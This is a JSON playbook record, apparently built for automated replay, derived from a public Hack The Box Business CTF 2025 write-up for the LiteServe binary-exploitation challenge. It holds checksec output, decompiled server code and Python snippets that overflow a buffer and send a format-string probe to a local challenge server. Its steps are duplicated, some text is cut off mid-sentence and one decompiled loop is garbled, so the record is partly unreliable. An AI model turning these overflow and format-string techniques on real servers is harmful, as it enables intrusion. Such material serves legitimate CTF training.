@@ -1,0 +1,332 @@
+{
+  "id": "hackthebox-business-ctf-2025-63b0152597a7",
+  "technique_id": "TECH-4EF5C7B31CD0AB77",
+  "name": "Synopsis",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "Business CTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "LiteServe ​ 30th April 2025 ​ Prepared By: 131LL ​ Challenge Author(s): 131LL ​ Difficulty: Easy ​ Classification: Official",
+  "concept": "LiteServe ​ 30th April 2025 ​ Prepared By: 131LL ​ Challenge Author(s): 131LL ​ Difficulty: Easy ​ Classification: Official",
+  "objective": "Reproduce the documented solution for Synopsis and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Basic debugging skills",
+    "Familiarity with buffer overflows",
+    "Basic format string vulnerability exploitation"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "hackthebox/business-ctf-2025",
+    "url": "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/LiteServe/README.md",
+    "author": "hackthebox",
+    "license": "not stated",
+    "path": "pwn/LiteServe/README.md",
+    "commit": "2fe100549cd0f344d2fd4bb055fb4df0679aecec",
+    "retrieved_at": "2026-11-27T10:06:25.447791+00:00",
+    "content_sha256": "af6d0333172d1a6c462cfccf432c171ef7453e772d2e24d2f6e1492df722744b",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "5c4fb979bb3a5bf694232a99150da2baa240784b466c2607fd46bbb257c81f8c",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 4,
+      "passed": 3,
+      "failed": 1,
+      "skipped": 3,
+      "failures": [
+        {
+          "step": 1,
+          "kind": "bash",
+          "error": "bash: line 6: `  PIE:      No PIE (0x400000)'"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/LiteServe/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/hackthebox/business-ctf-2025/blob/2fe100549cd0f344d2fd4bb055fb4df0679aecec/pwn/LiteServe/README.md"
+  ],
+  "source_repository": "hackthebox/business-ctf-2025",
+  "author": "hackthebox",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 3/4 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:06:25.447862+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Synopsis",
+      "buffer_overflow",
+      "Business CTF 2025"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "protections",
+      "phase": "analysis",
+      "title": "Protections",
+      "action": "Let's start by running checksec against the binary we are given: The only thing that stands out is that PIE is not enabled.",
+      "purpose": "",
+      "precondition": "",
+      "command": "checksec --file=server\n  Arch:     amd64-64-little\n  RELRO:    Partial RELRO\n  Stack:    Canary found\n  NX:       NX enabled\n  PIE:      No PIE (0x400000)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Disassembly ⛏️",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "disassembly",
+      "phase": "analysis",
+      "title": "Disassembly ⛏️",
+      "action": "Let's take a closer look using Ghidra. There is plenty of code here, so we will focus on the interesting parts. A new thread opens to handle each client that connects. A ctx struct is used for each request to keep track of data sent to the server, and data the server will be sending back. There is also a ctx->debug field that is used throughout the code, printing info messages when set to true. In the main() function, a global variable PRIV_MODE is initialized to \"OFF\": It is later used in the e",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "void init_ctx(ctx_t *ctx,_Bool debug_mode)\n{\n  _Bool debug_mode_local;\n  ctx_t *ctx_local;\n  \n  if (debug_mode) {\n    puts(\"init_ctx()\");\n  }\n  memset(ctx,0,1000000);\n  memset(ctx->method,0,0x10);\n  memset(ctx->route,0,0x80);\n  memset(ctx->http_version,0,0x10);\n  memset(ctx->filepath,0,0x80);\n  memset(ctx->file_extension,0,0x24);\n  memset(ctx->host_header,0,0x80);\n  memset(ctx->user_agent_header,0,0x80);\n  memset(ctx->accept_header,0,0x80);\n  memset(ctx->accept_language_header,0,0x80);\n  memset(ctx->accept_encoding_header,0,0x80);\n  memset(ctx->connection_header,0,0x80);\n  memset(ctx->status,0,0x10);\n  memset(ctx->response,0,1000000);\n  memset(ctx->mime_type,0,0x20);\n  ctx->debug = debug_mode;\n  return;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "return files that have a \".",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "disassembly-command-2",
+      "phase": "analysis",
+      "title": "Disassembly ⛏️ (command 2)",
+      "action": "Let's take a closer look using Ghidra. There is plenty of code here, so we will focus on the interesting parts. A new thread opens to handle each client that connects. A ctx struct is used for each request to keep track of data sent to the server, and data the server will be sending back. There is also a ctx->debug field that is used throughout the code, printing info messages when set to true. In the main() function, a global variable PRIV_MODE is initialized to \"OFF\": It is later used in the e",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "priv_mode = getenv(\"PRIV_MODE\");\nif (priv_mode == (char *)0x0) {\n  PRIV_MODE[0] = 'O';\n  PRIV_MODE[1] = 'F';\n  PRIV_MODE[2] = 'F';\n  PRIV_MODE[3] = '\\0';\n}\nelse {\n  iVar2 = strcmp(priv_mode,\"ON\");\n  if (iVar2 == 0) {\n    PRIV_MODE[0] = 'O';\n    PRIV_MODE[1] = 'N';\n    PRIV_MODE[2] = '\\0';\n  }\n  else {\n    PRIV_MODE[0] = 'O';\n    PRIV_MODE[1] = 'F';\n    PRIV_MODE[2] = 'F';\n    PRIV_MODE[3] = '\\0';\n  }\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "return files that have a \".",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "disassembly-command-3",
+      "phase": "analysis",
+      "title": "Disassembly ⛏️ (command 3)",
+      "action": "Let's take a closer look using Ghidra. There is plenty of code here, so we will focus on the interesting parts. A new thread opens to handle each client that connects. A ctx struct is used for each request to keep track of data sent to the server, and data the server will be sending back. There is also a ctx->debug field that is used throughout the code, printing info messages when set to true. In the main() function, a global variable PRIV_MODE is initialized to \"OFF\": It is later used in the e",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "_Bool extension_is_allowed(ctx_t *ctx)\n\n{\n  long lVar1;\n  _Bool _Var2;\n  int iVar3;\n  size_t __n;\n  long in_FS_OFFSET;\n  ctx_t *ctx_local;\n  size_t n;\n  size_t i;\n  char *allowed_extensions [7];\n  \n  lVar1 = *(long *)(in_FS_OFFSET + 0x28);\n  if (ctx->debug != false) {\n    puts(\"extension_is_allowed()\");\n  }\n  n = 2;\n  allowed_extensions[0] = \"html\";\n  allowed_extensions[1] = \"htm\";\n  allowed_extensions[2] = \"txt\";\n  allowed_extensions[3] = \"jpg\";\n  allowed_extensions[4] = \"jpeg\";\n  allowed_extensions[5] = \"png\";\n  allowed_extensions[6] = \"pdf\";\n  iVar3 = strcmp(PRIV_MODE,\"ON\");\n  if (iVar3 == 0) {\n    n = 7;\n  }\n  i = 0;\n  do {\n    if (n file_extension,allowed_extensions[i],__n);\n    if (iVar3 == 0) {\n      _Var2 = true;\n      goto LAB_00402378;\n    }\n    i = i + 1;\n  } while( true );\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "return files that have a \".",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "So, to recap, we will be exploiting a buffer overflow and a format string vulnerability. They both need to happen on the same request, since a new ctx struct is used for every request, and thus the overwrite on ctx->debug through the buffer overflow would be useless on the next request we send. Let's start with a basic template for our challenge: The first part is very easy, we will simply write one byte past the size of the mime type buffer (32 bytes), overwriting the ctx->debug field with a no",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport socket\nfrom pwn import *\n\n_bin = \"../challenge/server\"\nelf = ELF(_bin, checksec=False)\ncontext.binary = elf\n\nip = \"localhost\"\nport = 1337\n\nsock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\nsock.connect((ip, port))",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-2",
+      "phase": "exploitation",
+      "title": "Exploitation (command 2)",
+      "action": "So, to recap, we will be exploiting a buffer overflow and a format string vulnerability. They both need to happen on the same request, since a new ctx struct is used for every request, and thus the overwrite on ctx->debug through the buffer overflow would be useless on the next request we send. Let's start with a basic template for our challenge: The first part is very easy, we will simply write one byte past the size of the mime type buffer (32 bytes), overwriting the ctx->debug field with a no",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# overflow ctx->debug\nroute = b\"xxxx.html\"\nroute += b\"A\" * (33 - 4) # \"html\" len = 4",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-3",
+      "phase": "exploitation",
+      "title": "Exploitation (command 3)",
+      "action": "So, to recap, we will be exploiting a buffer overflow and a format string vulnerability. They both need to happen on the same request, since a new ctx struct is used for every request, and thus the overwrite on ctx->debug through the buffer overflow would be useless on the next request we send. Let's start with a basic template for our challenge: The first part is very easy, we will simply write one byte past the size of the mime type buffer (32 bytes), overwriting the ctx->debug field with a no",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "def send_req_pload(route, headers={}):\n  request = b\"GET \" + route + b\" HTTP/1.1\\r\\n\"\n  for key, value in headers.items():\n    if isinstance(key, str): key = key.encode()\n    if isinstance(value, str): value = value.encode()\n    request += key + b\": \" + value + b\"\\r\\n\"\n  request += b\"\\r\\n\"\n  sock.sendall(request)\n\nheader_pload = b\"curl\" # \"/\" missaligns the payload - skip it since its not being checked\n\n# use this to find the offset ( = 8 )\nheader_pload += b\"AAAAAAAA%8$p\"\n\nheaders = {\"Connection\": \"close\", \"User-Agent\": header_pload}\n\nsend_req_pload(route, headers=headers)\n\n# Close the socket\nsock.close()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "protections",
+      "phase": "analysis",
+      "title": "Protections",
+      "action": "Let's start by running checksec against the binary we are given: The only thing that stands out is that PIE is not enabled.",
+      "purpose": "",
+      "precondition": "",
+      "command": "checksec --file=server\n  Arch:     amd64-64-little\n  RELRO:    Partial RELRO\n  Stack:    Canary found\n  NX:       NX enabled\n  PIE:      No PIE (0x400000)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Disassembly ⛏️",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "disassembly",
+      "phase": "analysis",
+      "title": "Disassembly ⛏️",
+      "action": "Let's take a closer look using Ghidra. There is plenty of code here, so we will focus on the interesting parts. A new thread opens to handle each client that connects. A ctx struct is used for each request to keep track of data sent to the server, and data the server will be sending back. There is also a ctx->debug field that is used throughout the code, printing info messages when set to true. In the main() function, a global variable PRIV_MODE is initialized to \"OFF\": It is later used in the e",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "void init_ctx(ctx_t *ctx,_Bool debug_mode)\n{\n  _Bool debug_mode_local;\n  ctx_t *ctx_local;\n  \n  if (debug_mode) {\n    puts(\"init_ctx()\");\n  }\n  memset(ctx,0,1000000);\n  memset(ctx->method,0,0x10);\n  memset(ctx->route,0,0x80);\n  memset(ctx->http_version,0,0x10);\n  memset(ctx->filepath,0,0x80);\n  memset(ctx->file_extension,0,0x24);\n  memset(ctx->host_header,0,0x80);\n  memset(ctx->user_agent_header,0,0x80);\n  memset(ctx->accept_header,0,0x80);\n  memset(ctx->accept_language_header,0,0x80);\n  memset(ctx->accept_encoding_header,0,0x80);\n  memset(ctx->connection_header,0,0x80);\n  memset(ctx->status,0,0x10);\n  memset(ctx->response,0,1000000);\n  memset(ctx->mime_type,0,0x20);\n  ctx->debug = debug_mode;\n  return;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "return files that have a \".",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "disassembly-command-2",
+      "phase": "analysis",
+      "title": "Disassembly ⛏️ (command 2)",
+      "action": "Let's take a closer look using Ghidra. There is plenty of code here, so we will focus on the interesting parts. A new thread opens to handle each client that connects. A ctx struct is used for each request to keep track of data sent to the server, and data the server will be sending back. There is also a ctx->debug field that is used throughout the code, printing info messages when set to true. In the main() function, a global variable PRIV_MODE is initialized to \"OFF\": It is later used in the e",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "priv_mode = getenv(\"PRIV_MODE\");\nif (priv_mode == (char *)0x0) {\n  PRIV_MODE[0] = 'O';\n  PRIV_MODE[1] = 'F';\n  PRIV_MODE[2] = 'F';\n  PRIV_MODE[3] = '\\0';\n}\nelse {\n  iVar2 = strcmp(priv_mode,\"ON\");\n  if (iVar2 == 0) {\n    PRIV_MODE[0] = 'O';\n    PRIV_MODE[1] = 'N';\n    PRIV_MODE[2] = '\\0';\n  }\n  else {\n    PRIV_MODE[0] = 'O';\n    PRIV_MODE[1] = 'F';\n    PRIV_MODE[2] = 'F';\n    PRIV_MODE[3] = '\\0';\n  }\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "return files that have a \".",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "disassembly-command-3",
+      "phase": "analysis",
+      "title": "Disassembly ⛏️ (command 3)",
+      "action": "Let's take a closer look using Ghidra. There is plenty of code here, so we will focus on the interesting parts. A new thread opens to handle each client that connects. A ctx struct is used for each request to keep track of data sent to the server, and data the server will be sending back. There is also a ctx->debug field that is used throughout the code, printing info messages when set to true. In the main() function, a global variable PRIV_MODE is initialized to \"OFF\": It is later used in the e",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "_Bool extension_is_allowed(ctx_t *ctx)\n\n{\n  long lVar1;\n  _Bool _Var2;\n  int iVar3;\n  size_t __n;\n  long in_FS_OFFSET;\n  ctx_t *ctx_local;\n  size_t n;\n  size_t i;\n  char *allowed_extensions [7];\n  \n  lVar1 = *(long *)(in_FS_OFFSET + 0x28);\n  if (ctx->debug != false) {\n    puts(\"extension_is_allowed()\");\n  }\n  n = 2;\n  allowed_extensions[0] = \"html\";\n  allowed_extensions[1] = \"htm\";\n  allowed_extensions[2] = \"txt\";\n  allowed_extensions[3] = \"jpg\";\n  allowed_extensions[4] = \"jpeg\";\n  allowed_extensions[5] = \"png\";\n  allowed_extensions[6] = \"pdf\";\n  iVar3 = strcmp(PRIV_MODE,\"ON\");\n  if (iVar3 == 0) {\n    n = 7;\n  }\n  i = 0;\n  do {\n    if (n file_extension,allowed_extensions[i],__n);\n    if (iVar3 == 0) {\n      _Var2 = true;\n      goto LAB_00402378;\n    }\n    i = i + 1;\n  } while( true );\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "return files that have a \".",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "So, to recap, we will be exploiting a buffer overflow and a format string vulnerability. They both need to happen on the same request, since a new ctx struct is used for every request, and thus the overwrite on ctx->debug through the buffer overflow would be useless on the next request we send. Let's start with a basic template for our challenge: The first part is very easy, we will simply write one byte past the size of the mime type buffer (32 bytes), overwriting the ctx->debug field with a no",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport socket\nfrom pwn import *\n\n_bin = \"../challenge/server\"\nelf = ELF(_bin, checksec=False)\ncontext.binary = elf\n\nip = \"localhost\"\nport = 1337\n\nsock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\nsock.connect((ip, port))",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-2",
+      "phase": "exploitation",
+      "title": "Exploitation (command 2)",
+      "action": "So, to recap, we will be exploiting a buffer overflow and a format string vulnerability. They both need to happen on the same request, since a new ctx struct is used for every request, and thus the overwrite on ctx->debug through the buffer overflow would be useless on the next request we send. Let's start with a basic template for our challenge: The first part is very easy, we will simply write one byte past the size of the mime type buffer (32 bytes), overwriting the ctx->debug field with a no",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# overflow ctx->debug\nroute = b\"xxxx.html\"\nroute += b\"A\" * (33 - 4) # \"html\" len = 4",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-3",
+      "phase": "exploitation",
+      "title": "Exploitation (command 3)",
+      "action": "So, to recap, we will be exploiting a buffer overflow and a format string vulnerability. They both need to happen on the same request, since a new ctx struct is used for every request, and thus the overwrite on ctx->debug through the buffer overflow would be useless on the next request we send. Let's start with a basic template for our challenge: The first part is very easy, we will simply write one byte past the size of the mime type buffer (32 bytes), overwriting the ctx->debug field with a no",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "def send_req_pload(route, headers={}):\n  request = b\"GET \" + route + b\" HTTP/1.1\\r\\n\"\n  for key, value in headers.items():\n    if isinstance(key, str): key = key.encode()\n    if isinstance(value, str): value = value.encode()\n    request += key + b\": \" + value + b\"\\r\\n\"\n  request += b\"\\r\\n\"\n  sock.sendall(request)\n\nheader_pload = b\"curl\" # \"/\" missaligns the payload - skip it since its not being checked\n\n# use this to find the offset ( = 8 )\nheader_pload += b\"AAAAAAAA%8$p\"\n\nheaders = {\"Connection\": \"close\", \"User-Agent\": header_pload}\n\nsend_req_pload(route, headers=headers)\n\n# Close the socket\nsock.close()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python",
+    "pwntools",
+    "checksec",
+    "file",
+    "ghidra"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:06:26.300026+00:00",
+  "updated_at": "2026-11-27T10:06:26.300044+00:00"
+}
